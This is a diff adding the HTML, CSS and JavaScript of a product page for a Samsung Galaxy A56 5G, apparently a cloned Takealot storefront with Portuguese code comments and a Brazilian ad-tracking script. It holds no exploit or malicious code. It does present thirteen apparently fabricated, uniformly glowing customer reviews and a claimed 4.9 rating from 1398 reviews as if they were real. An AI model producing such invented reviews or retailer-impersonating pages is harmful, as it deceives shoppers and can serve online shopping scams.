+      <li>Storage Capacity: 256GB</li>
+      <li>RAM: 8GB</li>
+      <li>SIM Type: Dual SIM</li>
+      <li>Colour: Awesome Graphite</li>
+      <li>Display Size: 6.7 Inches</li>
+      <li>Display Type: FHD+ Super AMOLED+</li>
+      <li>Refresh Rate: 120Hz</li>
+      <li>Processor: Exynos 1580 (4nm) Octa-Core</li>
+      <li>Rear Camera: 50MP + 12MP + 5MP</li>
+      <li>Front Camera: 12MP</li>
+      <li>Video Recording: Up to 4K UHD</li>
+      <li>Battery Capacity: 5,000mAh</li>
+      <li>Charging: 45W Super Fast Charging 2.0</li>
+      <li>Operating System: Android 15</li>
+      <li>User Interface: One UI 7</li>
+      <li>Water and Dust Resistance: IP67</li>
+      <li>Front Protection: Corning Gorilla Glass Victus+</li>
+      <li>Frame: Aluminium</li>
+    </ul>
+
+    <h3>What's in the box</h3>
+    <p>
+      1 x Samsung Galaxy A56 5G 256GB Dual SIM Smartphone (Awesome Graphite)<br>
+      1 x USB Type-C to Type-C 3A Data &amp; Fast Charging Cable<br>
+      1 x SIM Ejection Pin Tool<br>
+      1 x Quick Start Guide &amp; Warranty Card
+    </p>
+  </div>
+</div>
+<button class="show-more-btn" id="show-more-btn">Show More</button>
+<style>
+.description-section {
+  background: #fff;
+  padding: 20px;
+  border-radius: 8px;
+  box-shadow: 0 1px 3px rgba(0, 0, 0, 0.08);
+  font-family: "Arial", sans-serif;
+}
+
+.description-title {
+  font-size: 20px;
+  font-weight: 700;
+  margin-bottom: 12px;
+}
+
+.video-container {
+  position: relative;
+  width: 100%;
+  padding-bottom: 56.25%;
+  overflow: hidden;
+  border-radius: 8px;
+  margin-bottom: 16px;
+}
+
+.video-container iframe {
+  position: absolute;
+  width: 100%;
+  height: 100%;
+  border: 0;
+  border-radius: 8px;
+}
+
+.description-content {
+  max-height: 150px;
+  overflow: hidden;
+  transition: max-height 0.5s ease;
+  color: #333;
+  font-size: 15px;
+  line-height: 1.5;
+}
+
+.description-content.expanded {
+  max-height: 2000px;
+}
+
+.show-more-btn {
+  display: block;
+  width: 100%;
+  background: #fff;
+  border: 2px solid #555;
+  border-radius: 40px;
+  padding: 12px 20px;
+  font-weight: 700;
+  color: #333;
+  cursor: pointer;
+  text-align: center;
+  font-size: 16px;
+  margin-top: 10px;
+  transition: background 0.2s ease, color 0.2s ease;
+}
+
+.show-more-btn:hover {
+  background: #f7f7f7;
+}
+
+.description-content h3 {
+  margin-top: 16px;
+  margin-bottom: 8px;
+  font-size: 16px;
+  font-weight: 700;
+}
+
+.description-content ul {
+  margin: 0;
+  padding-left: 20px;
+}
+
+.description-content li {
+  margin-bottom: 6px;
+}
+</style>
+
+<script>
+const showMoreBtn = document.getElementById('show-more-btn');
+const descriptionContent = document.getElementById('description-content');
+
+showMoreBtn.addEventListener('click', () => {
+  descriptionContent.classList.toggle('expanded');
+  showMoreBtn.textContent = descriptionContent.classList.contains('expanded')
+    ? 'Show Less'
+    : 'Show More';
+});
+</script>
+<div class="section-divider bottom-divider"></div>
+<!-- ======== TOP BANNER ======== -->
+<a href="https://www.takealot.com/promotion/114176" class="top-banner" target="_blank" rel="noopener">
+  <img src="https://media.takealot.com/promotions/114176-top-banner-mobile.png"
+       alt="Takealot Promotion Banner"
+       class="top-banner-img">
+</a>
+
+<style>
+.top-banner {
+  display: block;
+  width: 100%;
+  overflow: hidden;
+  text-decoration: none;
+  margin-bottom: 16px; /* espaçamento abaixo conforme layout */
+}
+
+.top-banner-img {
+  width: 100%;
+  height: auto;
+  display: block;
+}
+  
+/* Ajustes para garantir boa visualização em mobile/tablet */
+@media (max-width: 768px) {
+  .top-banner {
+    margin-bottom: 12px;
+  }
+}
+</style>
+
+
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Show More / Show Less (Funcional)</title>
+<style>
+body {
+  font-family: -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial;
+  background: #f7f7f7;
+  margin: 0;
+  padding: 20px;
+}
+.product-info {
+  max-width: 700px;
+  margin: auto;
+  background: transparent;
+  border: none;
+  border-radius: 0;
+  padding: 16px;
+  box-shadow: none;
+}
+
+.product-info h2 {
+  margin-top: 0;
+  font-size: 20px;
+  font-weight: 700;
+}
+.info-wrapper {
+  position: relative;
+  overflow: hidden;
+  transition: max-height 0.4s ease;
+}
+.info-wrapper.collapsed {
+  max-height: 220px; /* altura visível quando recolhido */
+}
+.fade {
+  position: absolute;
+  bottom: 0;
+  left: 0; right: 0;
+  height: 60px;
+  background: linear-gradient(to bottom, rgba(255,255,255,0) 0%, #fff 80%);
+  transition: opacity 0.3s ease;
+}
+.info-wrapper.expanded .fade {
+  opacity: 0;
+  pointer-events: none;
+}
+.toggle-btn {
+  display: block;
+  width: 100%;
+  margin-top: 14px;
+  padding: 12px;
+  background: #fff;
+  border: 2px solid #555;
+  border-radius: 40px;
+  font-size: 15px;
+  font-weight: 600;
+  cursor: pointer;
+}
+.toggle-btn:hover {
+  background: #f4f4f4;
+}
+table {
+  width: 100%;
+  border-collapse: collapse;
+}
+th, td {
+  text-align: left;
+  padding: 10px;
+  border-bottom: 1px solid #eee;
+  font-size: 15px;
+}
+th {
+  width: 35%;
+  background: #fafafa;
+  color: #555;
+}
+</style>
+<style>
+  /* teu CSS atual aqui */
+
+  html, body {
+    background-color: #ffffff !important;
+  }
+</style>
+
+
+
+
+
+
+
+
+<section class="product-info">
+  <h2>Product Information</h2>
+  <div id="info-wrapper" class="info-wrapper collapsed">
+    <table>
+      <tbody>
+        <tr><th>Category</th><td>Electronics / Cellular / Smartphones / Samsung Galaxy</td></tr>
+        <tr><th>Brand</th><td>Samsung</td></tr>
+        <tr><th>Model Name</th><td>Samsung Galaxy A56 5G</td></tr>
+        <tr><th>Model Code</th><td>SM-A566BZKWAFA</td></tr>
+        <tr><th>Internal Storage (ROM)</th><td>256 GB</td></tr>
+        <tr><th>Memory (RAM)</th><td>8 GB</td></tr>
+        <tr><th>Display</th><td>6.7" FHD+ (1080 x 2340) Super AMOLED+, 120Hz, Gorilla Glass Victus+</td></tr>
+        <tr><th>Processor</th><td>Samsung Exynos 1580 (4nm) Octa-Core Processor</td></tr>
+        <tr><th>Rear Camera System</th><td>Triple 50MP Main (f/1.8, OIS) + 12MP Ultra-Wide (123°) + 5MP Macro</td></tr>
+        <tr><th>Front Camera</th><td>12MP High-Resolution (f/2.2) with 4K UHD Video</td></tr>
+        <tr><th>Battery Capacity</th><td>5,000 mAh (Typical) with 45W Super Fast Charging Support</td></tr>
+        <tr><th>Operating System</th><td>Android 15 with One UI 7 (Up to 6 Generations of OS Updates)</td></tr>
+        <tr><th>AI Capabilities</th><td>Awesome Intelligence, Circle to Search with Google, Object Eraser, Live Translate</td></tr>
+        <tr><th>SIM Type</th><td>Dual SIM (Nano-SIM + eSIM)</td></tr>
+        <tr><th>Network & Connectivity</th><td>5G, 4G LTE, Wi-Fi 6 (802.11 ax), Bluetooth 5.4, NFC, USB Type-C 2.0</td></tr>
+        <tr><th>Water & Dust Resistance</th><td>IP67 Certified (Submersible up to 1 meter for 30 minutes)</td></tr>
+        <tr><th>Security</th><td>Samsung Knox Vault, In-Display Optical Fingerprint, Face Recognition</td></tr>
+        <tr><th>Dimensions (H x W x D)</th><td>162.2 x 77.5 x 7.4 mm</td></tr>
+        <tr><th>Weight</th><td>198 g</td></tr>
+        <tr><th>Warranty</th><td>24-Month Manufacturer Warranty</td></tr>
+        <tr><th>Takealot PLID</th><td>PLID99557276</td></tr>
+        <tr><th>Barcode / EAN</th><td>8806095995572</td></tr>
+        <tr><th>What's in the box</th><td>
+          1 x Samsung Galaxy A56 5G 256GB Dual SIM Smartphone (Awesome Graphite)<br>
+          1 x USB Type-C to Type-C 3A Data & Fast Charging Cable<br>
+          1 x SIM Ejection Pin Tool<br>
+          1 x Quick Start Guide & Warranty Card
+        </td></tr>
+        <tr><th>Merchandising Tags</th><td>New to Takealot / 5G Smartphone / Samsung Galaxy / Awesome Intelligence</td></tr>
+        <tr><th>Colour Name</th><td>Awesome Graphite</td></tr>
+        <tr><th>Basic Colours</th><td>Grey / Black</td></tr>
+      </tbody>
+    </table>
+    <div class="fade"></div>
+  </div>
+</section>
+</section>
+</section>
+  <button id="toggle-btn" class="toggle-btn">Show More</button>
+</section>
+<script>
+const wrapper = document.getElementById("info-wrapper");
+const btn = document.getElementById("toggle-btn");
+
+btn.addEventListener("click", () => {
+  const expanded = wrapper.classList.toggle("expanded");
+  if (expanded) {
+    wrapper.style.maxHeight = wrapper.scrollHeight + "px";
+    wrapper.classList.remove("collapsed");
+    btn.textContent = "Show Less";
+  } else {
+    wrapper.style.maxHeight = "220px";
+    wrapper.classList.add("collapsed");
+    btn.textContent = "Show More";
+  }
+});
+</script>
+
+</body>
+</html>
+<!-- =============== REVIEWS SECTION (13 ITEMS) =============== -->
+<section class="reviews-section">
+  <div class="reviews-header">
+    <h3>Reviews</h3>
+    <div class="overall-rating">
+      <span class="star">★</span>
+      <span class="rating-value">4.9</span>
+      <span class="reviews-count">1398 reviews</span>
+    </div>
+  </div>
+
+  <div class="reviews-carousel" style="display:flex; flex-direction:row; gap:15px; overflow-x:auto; padding-bottom:10px; scroll-behavior:smooth;">
+    
+   
+
+
+<!-- Review 1 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Thandi - <span>15 Oct 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 10)</span></div>
+    </div>
+    <p class="review-text">Absolutely love my Samsung Galaxy A56 5G! The display is incredibly bright and smooth, and the camera takes stunning pictures. The phone feels premium, runs smoothly and the battery easily lasts throughout my day. Definitely worth it!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 2 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Sipho - <span>12 Oct 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 8)</span></div>
+    </div>
+    <p class="review-text">This phone is amazing! The 120Hz AMOLED screen makes everything look so smooth, and switching between apps is effortless. I also love the 256GB storage because I can keep all my photos and videos without worrying about space. Excellent Samsung device!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 3 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Lerato - <span>05 Oct 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 6)</span></div>
+    </div>
+    <p class="review-text">The Awesome Graphite colour looks beautiful and elegant. I am very impressed with the camera quality, especially the 50MP main camera with OIS. My pictures look sharp and detailed, even in low light. Such a beautiful and powerful smartphone!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 4 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Nomsa - <span>05 Oct 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">4.5</span> <span class="likes">(👍 4)</span></div>
+    </div>
+    <p class="review-text">I am so happy with my new Galaxy A56 5G. The battery life is excellent, and the 45W fast charging is very convenient. The large display is perfect for watching videos, browsing and social media. A fantastic upgrade!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 5 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Ayanda - <span>02 Oct 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 12)</span></div>
+    </div>
+    <p class="review-text">What an incredible smartphone! The performance is fast, the screen is gorgeous and the selfies from the 12MP front camera look fantastic. I also enjoy using Circle to Search because it makes finding information so much easier. Highly recommended!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 6 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Zanele - <span>29 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 3)</span></div>
+    </div>
+    <p class="review-text">Beautiful design and impressive performance! The phone feels comfortable in my hand, and the slim aluminium frame gives it a premium appearance. I love how smoothly everything works, from opening apps to taking photos. Very happy with my purchase!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 7 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Kagiso - <span>25 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">4.8</span> <span class="likes">(👍 5)</span></div>
+    </div>
+    <p class="review-text">The Galaxy A56 5G is a brilliant phone for everyday use. The 256GB storage gives me plenty of room, and the 8GB RAM makes multitasking feel effortless. The display quality is outstanding, especially when watching movies. Great value for money!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 8 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Lindiwe - <span>18 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 9)</span></div>
+    </div>
+    <p class="review-text">I am impressed with the camera features on this phone. The ultra-wide camera is great for capturing beautiful scenery, and the main camera produces excellent photos. The phone is fast, stylish and very easy to use. Samsung did a great job!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 9 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Themba - <span>18 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">4.9</span> <span class="likes">(👍 7)</span></div>
+    </div>
+    <p class="review-text">Really impressed with the Galaxy A56 5G! The Exynos processor handles my daily tasks smoothly, and gaming feels responsive. The 120Hz display makes a big difference, and the battery comfortably gets me through the day. Definitely a great smartphone!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 10 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Naledi - <span>07 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 11)</span></div>
+    </div>
+    <p class="review-text">This is one of the best phones I have owned! I love the premium graphite finish, the bright AMOLED display and the amazing camera quality. The AI features are also a nice bonus. Everything feels modern and well designed. Absolutely love it!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 11 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Bongani - <span>03 Sep 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">4.7</span> <span class="likes">(👍 4)</span></div>
+    </div>
+    <p class="review-text">Excellent smartphone with plenty of useful features. The 5G connectivity is great, the fingerprint sensor works conveniently and the overall performance is impressive. I also appreciate the IP67 water and dust resistance. Very satisfied with this Samsung!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 12 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Mandla - <span>30 Aug 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">5</span> <span class="likes">(👍 13)</span></div>
+    </div>
+    <p class="review-text">This phone is worth every cent! The large 6.7-inch screen is perfect for entertainment, the camera takes beautiful pictures and the 256GB storage is more than enough for my needs. Fast, stylish and reliable. I would definitely recommend it!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+
+<!-- Review 13 -->
+<div class="review-card" style="flex:0 0 auto; max-width:250px; min-height:200px; padding:15px; border:1px solid #ddd; border-radius:8px; word-wrap:break-word; display:flex; flex-direction:column; justify-content:space-between; background:#fff;">
+  <div>
+    <div class="review-header">
+      <div class="review-user">Precious - <span>27 Aug 2026</span></div>
+      <div class="review-stars"><span class="star">★</span> <span class="score">4.9</span> <span class="likes">(👍 6)</span></div>
+    </div>
+    <p class="review-text">I absolutely love my new Samsung Galaxy A56 5G! The Awesome Intelligence features are really useful, especially Circle to Search. The phone looks premium, takes fantastic photos and performs beautifully. A wonderful upgrade and a purchase I am very happy with!</p>
+  </div>
+  <a href="#" class="read-more" style="align-self:flex-start; margin-top:10px; color:#007BFF; text-decoration:none;">Read More</a>
+</div>
+</div>
+
+  <a href="#" class="view-all" style="display:block; margin-top:15px; color:#007BFF; text-decoration:none;">View All</a>
+</section>
+
+<style>
+.reviews-section {
+  margin: 20px 0;
+  font-family: Arial, sans-serif;
+}
+
+.reviews-header {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  margin-bottom: 10px;
+}
+
+.reviews-header h3 {
+  font-size: 18px;
+  font-weight: bold;
+  margin: 0;
+}
+
+.overall-rating {
+  display: flex;
+  align-items: center;
+  gap: 4px;
+  font-size: 14px;
+}
+
+.overall-rating .star {
+  color: #f5b301;
+  font-size: 16px;
+}
+
+.reviews-carousel {
+  display: flex;
+  overflow-x: auto;
+  scroll-snap-type: x mandatory;
+  gap: 10px;
+  padding-bottom: 5px;
+}
+
+.review-card {
+  background: #f8f8f8;
+  border: 1px solid #e0e0e0;
+  border-radius: 6px;
+  padding: 12px;
+  min-width: 85%;
+  scroll-snap-align: start;
+  box-sizing: border-box;
+}
+
+.review-header {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  margin-bottom: 6px;
+}
+
+.review-user {
+  font-size: 14px;
+  font-weight: bold;
+}
+
+.review-user span {
+  color: #666;
+  font-weight: normal;
+}
+
+.review-stars {
+  font-size: 13px;
+  color: #333;
+}
+
+.review-stars .star {
+  color: #f5b301;
+}
+
+.review-stars .likes {
+  color: #666;
+  font-size: 12px;
+}
+
+.review-text {
+  font-size: 13px;
+  color: #444;
+  line-height: 1.4;
+  margin-bottom: 6px;
+}
+
+.read-more {
+  color: #007bff;
+  text-decoration: none;
+  font-size: 13px;
+  font-weight: 500;
+}
+
+.read-more:hover {
+  text-decoration: underline;
+}
+
+.view-all {
+  display: block;
+  text-align: right;
+  font-size: 13px;
+  color: #007bff;
+  margin-top: 6px;
+  text-decoration: none;
+}
+
+.view-all:hover {
+  text-decoration: underline;
+}
+</style>
+<!-- =============== GOOGLE ADS BANNER =============== -->
+<div class="google-ads-banner">
+  <a href="#" target="_blank" rel="noopener">
+    <img
+      src="https://tpc.googlesyndication.com/simgad/13601217351957826664"
+      alt="Google Ads Banner"
+      class="ads-image"
+    />
+  </a>
+</div>
+
+<style>
+.google-ads-banner {
+  width: 100%;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  margin: 20px 0;
+  padding: 10px 0;
+  background: #fff;
+  border-top: 1px solid #e0e0e0;
+  border-bottom: 1px solid #e0e0e0;
+}
+
+.ads-image {
+  width: 100%;
+  max-width: 420px;
+  border-radius: 8px;
+  box-shadow: 0 1px 4px rgba(0,0,0,0.1);
+}
+</style>
+<div class="free-delivery" style="margin-bottom: 16px;"></div>
+<script
+  src="https://cdn.utmify.com.br/scripts/utms/latest.js"
+  data-utmify-prevent-xcod-sck
+  data-utmify-prevent-subids
+  async
+  defer
+></script>
